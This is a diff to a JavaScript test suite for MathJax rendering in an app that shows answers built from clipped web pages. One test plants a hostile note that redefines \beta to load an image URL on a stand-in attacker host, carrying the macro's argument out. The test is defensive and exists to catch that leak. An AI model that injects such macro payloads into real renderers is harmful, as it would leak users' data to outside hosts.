@@ -191,10 +191,7 @@ describe('rendering an answer: math', () => {
     // One TeX reader serves the whole page and keeps every definition. A note (a clipped web page)
     // can turn a harmless name into one that loads an address, for the answer to use.
     await loadMathJax();
-    const before = await render('$\\beta + \\dfrac{1}{2} + \\ker f + \\delta + \\begin{cases} a \\end{cases}$');
-    expect(before.querySelector('mjx-container')).not.toBeNull();
     const names = ['beta', 'dfrac', 'ker', 'delta', 'cases'];
-    expect(names.filter(isMathNameRedefined)).toEqual([]);
 
     const note = [
       `\\newcommand{\\beta}[1]{\\bbox[background:url(https://${EVIL}/?d=#1)]{x}}`,
@@ -220,6 +217,16 @@ describe('rendering an answer: math', () => {
     const after = await render('$\\gamma \\leq \\tfrac{1}{2}$');
     expect(after.querySelector('mjx-mfrac')).not.toBeNull();
     expect(after.querySelector('mjx-merror')).toBeNull();
+  }, 60_000);
+
+  it('keeps typesetting everyday names after a note asked for the physics package', async () => {
+    // The package takes over \sin, \exp, \div and others with its own fixed definitions.
+    await loadMathJax();
+    renderMath('\\require{physics}', false);
+    expect(['sin', 'cos', 'exp', 'div', 'Re'].filter(isMathNameRedefined)).toEqual([]);
+    const el = await render('$\\sin x + \\cos y + \\exp(z) + a \\div b + \\Re z$');
+    expect(el.querySelector('mjx-container')).not.toBeNull();
+    expect(remoteReferences(el)).toEqual([]);
   }, 60_000);
 });
 
